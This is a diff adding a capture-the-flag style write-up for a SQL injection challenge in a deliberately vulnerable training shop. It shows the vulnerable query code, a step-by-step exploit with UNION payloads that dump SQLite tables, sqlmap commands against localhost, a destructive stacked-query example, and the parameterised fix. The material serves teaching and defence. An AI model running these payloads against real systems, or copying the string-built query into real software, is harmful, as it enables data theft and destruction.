@@ -35,7 +35,7 @@ Every entry below quotes both versions and explains the difference.
 | --- | --- | --- | --- | --- |
 | 5 | Hidden in plain sight (warm-up) | `warmup-comment` | 1 | [Built](#hidden-in-plain-sight-warmup-comment) |
 | 7 | IDOR on orders | `idor-orders` | 1 | [Built](#order-mix-up-idor-orders) |
-| 8 | SQL injection in search | `sqli-search` | 2 | Not built yet |
+| 8 | SQL injection in search | `sqli-search` | 2 | [Built](#search-party-sqli-search) |
 | 9 | Stored XSS in reviews | `xss-stored` | 2 | Not built yet |
 | 10 | DOM XSS in search highlighting | `xss-dom` | 3 | Not built yet |
 | 11 | Avatar upload bypass | `upload-avatar` | 3 | Not built yet |
@@ -336,3 +336,223 @@ her own orders.
   file downloads, exports and update/delete actions.
 - **Log and alert.** One account requesting hundreds of different order ids in
   a few minutes is a strong sign of IDOR scanning.
+
+---
+
+## Search party (`sqli-search`)
+
+**Category:** Injection · **Difficulty:** 2 ·
+**OWASP Top 10:** A03 Injection · **CWE-89:** Improper Neutralization of Special Elements used in an SQL Command
+
+### 1. The bug in one sentence
+
+Product search pastes the search term straight into the SQL text, so a search
+containing a quote can rewrite the query and read any table in the database.
+
+### 2. Where it is
+
+- `src/routes/products.js`: the `searchProductsUnsafely()` function and the
+  `router.get('/search', ...)` handler
+
+### 3. The vulnerable code
+
+```js
+// VULNERABLE
+function searchProductsUnsafely(q) {
+  const sql = `SELECT id, name, description, price_cents
+    FROM products
+    WHERE name LIKE '%${q}%' OR description LIKE '%${q}%'
+    ORDER BY name`;
+  return readonlyDb.prepare(sql).all();
+}
+```
+
+```js
+} catch (err) {
+  // VULNERABLE: the database's own error message is shown on the page.
+  errorMessage = `Database error: ${err.message}`;
+}
+```
+
+Two separate mistakes, working together:
+
+1. **`'%${q}%'`** puts the user's text *inside the SQL string itself*. The
+   developer meant `q` to be a value, sitting between the two quotes. But the
+   database receives one long piece of text and can't tell which characters
+   the developer wrote and which the user typed. If the user's text contains
+   a `'`, that quote **closes the string early**, and everything after it is
+   read as SQL.
+2. **`err.message` on the page** shows the attacker exactly how their input
+   broke the query, for example
+   `SELECTs to the left and right of UNION do not have the same number of result columns`.
+   That turns blind guessing into step-by-step feedback.
+
+A harmless-looking sign that something is wrong: in vulnerable mode,
+searching for **Spider's** gives `near "s": syntax error`. A real customer
+just broke the query by typing an apostrophe.
+
+### 4. Why it happens
+
+- **It's the most natural way to write it.** Building a string with the
+  value in it is how you'd write the query by hand, and it works in every
+  normal test.
+- **Home-made escaping.** Developers try to fix it by doubling quotes or
+  blocking words like `UNION` or `--`. Attackers get round these with other
+  quote characters, encodings, comments (`UN/**/ION`) or a different syntax.
+- **Places parameters can't go.** Table names, column names and
+  `ORDER BY` directions can't be `?` parameters. Developers who need a
+  dynamic sort order fall back to building the whole query as a string.
+- **Old code and side tools.** Reports, exports, admin panels and scripts
+  often get far less review than the main app.
+
+### 5. How it's exploited
+
+<details>
+<summary>Spoiler: the exploit</summary>
+
+The query the server runs is:
+
+```sql
+SELECT id, name, description, price_cents FROM products
+WHERE name LIKE '%<q>%' OR description LIKE '%<q>%' ORDER BY name
+```
+
+**1. Confirm the injection.** Search for a single quote: `'`. The page shows a
+database error, so the quote broke the SQL. That's the sign of injection.
+
+**2. Make the query always true.** Search for `' OR 1=1 --`. The query becomes:
+
+```sql
+... WHERE name LIKE '%' OR 1=1 --%' OR description LIKE ...
+```
+
+`'%'` closes the string, `OR 1=1` is always true, and `--` turns the rest of
+the line into a comment. All products come back. You now control the `WHERE` clause.
+
+**3. Find the number of columns.** A `UNION` adds a second query's rows to the
+first, but both must have the same number of columns. Try
+`' UNION SELECT 1 --`: the error says the column counts differ. Keep adding
+columns (`1, 2`, then `1, 2, 3`, ...) until the error goes away. It disappears at **4**.
+(Another way: `' ORDER BY 5 --` fails and `' ORDER BY 4 --` works.)
+
+**4. List the tables.** SQLite describes every table in a built-in table
+called `sqlite_master`. Put its columns where the page displays text: the
+product name and description are columns 2 and 3.
+
+```
+' UNION SELECT 1, name, sql, 1 FROM sqlite_master WHERE type='table' --
+```
+
+Extra "products" appear, named after each table, with their `CREATE TABLE`
+statements as the description. One of them is `secret_notes`, with columns
+`id`, `title`, `body`.
+
+**5. Read the table.**
+
+```
+' UNION SELECT id, title, body, 1 FROM secret_notes --
+```
+
+Two extra "products" appear. One reads `Launch flag: COBWEB{...}`.
+
+**With sqlmap** (an automated tool that finds and exploits SQL injection):
+
+```
+sqlmap -u "http://127.0.0.1:3000/search?q=silk" -p q --dbms=sqlite --tables
+sqlmap -u "http://127.0.0.1:3000/search?q=silk" -p q --dbms=sqlite -T secret_notes --dump
+```
+
+Doing it by hand first is worth it: sqlmap is much easier to use once you
+know what it's doing.
+
+</details>
+
+### 6. Impact
+
+- **Reading everything.** Any table the database user can read: other
+  customers' data, password hashes (here you can also dump `users`), session
+  data, API keys stored in the database.
+- **Changing or destroying data**, on databases and drivers that allow it,
+  through `UPDATE`, `DELETE`, `DROP` or stacked queries (several statements
+  separated by `;`).
+- **Taking over the server.** On some systems SQL injection can reach the
+  operating system, for example `xp_cmdshell` on Microsoft SQL Server or
+  `COPY ... TO PROGRAM` on PostgreSQL.
+- **Real examples.** The 2008 Heartland Payment Systems breach (over 100
+  million card numbers) and the 2015 TalkTalk breach (about 157,000 customers)
+  both started with SQL injection. In bug bounties it's typically rated high or critical.
+
+**Why it's limited in this lab.** The lab keeps the impact to reading,
+because CLAUDE.md forbids any challenge that leads to code execution:
+
+- The vulnerable query runs on a **read-only connection**
+  (`src/db/readonly.js`), so SQLite refuses any change.
+- better-sqlite3 runs **one statement at a time**. `'; DELETE FROM products; --`
+  fails with `The supplied SQL string contains more than one statement`. That
+  also rules out `ATTACH DATABASE`, which is a statement of its own.
+- `load_extension()`, SQLite's way to load native code, answers `not authorized`.
+
+These are lab guards: they stay on in both modes and aren't part of the
+challenge's fix. A real app shouldn't rely on them either.
+
+### 7. The fix
+
+```js
+// SECURE
+const searchProducts = db.prepare(
+  `SELECT id, name, description, price_cents
+   FROM products
+   WHERE name LIKE ? ESCAPE '\\' OR description LIKE ? ESCAPE '\\'
+   ORDER BY name`
+);
+
+const pattern = `%${escapeLike(q)}%`;
+results = searchProducts.all(pattern, pattern);
+```
+
+```js
+} catch (err) {
+  // SECURE: details go to the server log; the visitor learns nothing.
+  console.error(err);
+  errorMessage = 'Search is not working right now. Please try again.';
+}
+```
+
+**Why parameters fix it completely, not just mostly.** With `?`, the SQL text
+and the values travel to SQLite *separately*. `prepare()` hands SQLite the
+SQL with blanks in it. SQLite parses that into a plan ("look up products
+where name is like *some value*") **before it has seen any user input**. When
+`.all(pattern, pattern)` runs, the values are slotted into the blanks as plain
+data. The structure of the query is already fixed, so no character in the
+value (quotes, `--`, `UNION`) can change it. `' UNION SELECT ...` is simply a
+strange thing to search for, and matches no products.
+
+Escaping `%` and `_` (`escapeLike`) is separate. It isn't about security;
+it makes `%` in a search mean a real `%` rather than "anything".
+
+The generic error message is **defence in depth**: it doesn't stop injection,
+but if a different bug ever appeared, it wouldn't hand out a map.
+
+### 8. Fixing it in production
+
+- **Parameterise every query.** Use `?` or named parameters in raw SQL, or a
+  query builder or ORM that does it for you. Make "no string building in SQL"
+  a code review rule, and search for it: template strings or `+` near
+  `SELECT`, `WHERE`, `ORDER BY`.
+- **When a parameter can't go there** (table names, column names, sort
+  direction), use an **allowlist**: map the user's choice to one of a fixed
+  set of strings in your code, for example
+  `const sortColumn = { price: 'price_cents', name: 'name' }[req.query.sort] || 'name'`.
+  Never insert the user's text itself.
+- **Least privilege.** The app's database account should only have the
+  permissions it needs. Read-only pages can use a read-only account, and the
+  app's account should never be able to `DROP` tables or use OS features.
+- **Hide errors.** Show visitors a generic message, and log the details on the server.
+- **Test for it.** Run sqlmap or Burp Scanner against staging, use a static
+  analysis tool (Semgrep and CodeQL both have SQL injection rules) in CI, and
+  write tests that search for `'` and expect a normal page.
+- **A WAF is not the fix.** Web application firewalls block common payloads
+  but are regularly bypassed. They can buy time while the code is fixed.
+- **If it was exploited,** assume the whole database was read: rotate secrets
+  stored there, force password resets if hashes were exposed, and check your
+  breach-notification duties.
